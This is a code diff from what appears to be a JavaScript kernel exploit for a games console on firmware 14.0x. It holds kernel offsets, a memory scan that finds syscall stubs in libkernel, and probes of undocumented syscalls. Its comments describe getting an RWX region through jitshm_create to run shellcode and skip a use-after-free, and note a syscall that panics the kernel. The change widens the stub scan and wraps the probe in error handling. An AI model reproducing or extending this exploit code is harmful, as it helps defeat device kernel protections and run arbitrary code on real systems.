@@ -28,6 +28,11 @@ const S = {
   dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
+// syscall numbers used only by the optional surface probe below.
+// They are resolved into STATE.stubs when a libkernel stub exists, but their
+// absence is never fatal (unlike the S table above).
+const PROBE_SYS = [533, 534, 547, 622, 629, 653];
+
 /* offsets into the kernel image, firmware 14.00 / 14.02 / 14.04 */
 const K = {
   anchor:    0x00e6c30,
@@ -225,18 +230,23 @@ function seedStubs() {
     const n = S[k];
     if (!(c.stubAddr && c.stubAddr.has(n)) && !STATE.stubs[n]) need.add(n);
   }
-  if (!need.size) return [];
+  const scan = new Set(need);
+  for (const n of PROBE_SYS) {
+    if (!(c.stubAddr && c.stubAddr.has(n)) && !STATE.stubs[n]) scan.add(n);
+  }
+  if (!scan.size) return [];
 
   const base = c.libkernelBase;
   if (!base) return Array.from(need);
 
   const limit = (c.off && c.off.k_scan_stage1) || 0x200000;
-  for (let o = 0; o < limit && need.size; o += 16) {
+  for (let o = 0; o < limit && scan.size; o += 16) {
     const q = c.p.read8(base.add32(o));
     if ((q.low & 0x00ffffff) !== 0xc0c748 || (q.hi >>> 24) !== 0x49) continue;
     const n = ((q.low >>> 24) | ((q.hi & 0x00ffffff) << 8)) >>> 0;
-    if (!need.has(n)) continue;
+    if (!scan.has(n)) continue;
     STATE.stubs[n] = base.add32(o);
+    scan.delete(n);
     need.delete(n);
   }
   return Array.from(need);
@@ -1182,6 +1192,7 @@ async function attempt(ctx, opts) {
     // jitshm_create(533): kernel-sanctioned RWX allocator.
     // If fd>=0 we can skip UAF entirely: write shellcode to the mmap'd region and call it.
     if (is1404) {
+      try {
       const _jname = cstr("jit0");
       let _jfd = sc(533, _jname.at, 0x10000, 0).i32;
       say("[surf] jitshm_create(533) name='jit0' size=0x10000 flags=0 -> fd=" + _jfd + " e=" + host().errno());
@@ -1222,6 +1233,9 @@ async function attempt(ctx, opts) {
       // query_memory_protection(547): virtual memory query; triggers dmem_vmo_get_type panic
       const _qmp = sc(547, 0, 0, 0, 0).i32;
       say("[surf] query_memory_protection(547) -> ret=" + _qmp + " e=" + host().errno());
+      } catch (e) {
+        say("[surf] probe skipped: " + (e && e.message ? e.message : e));
+      }
     }
 
 // --- APM pre-flight probe ---
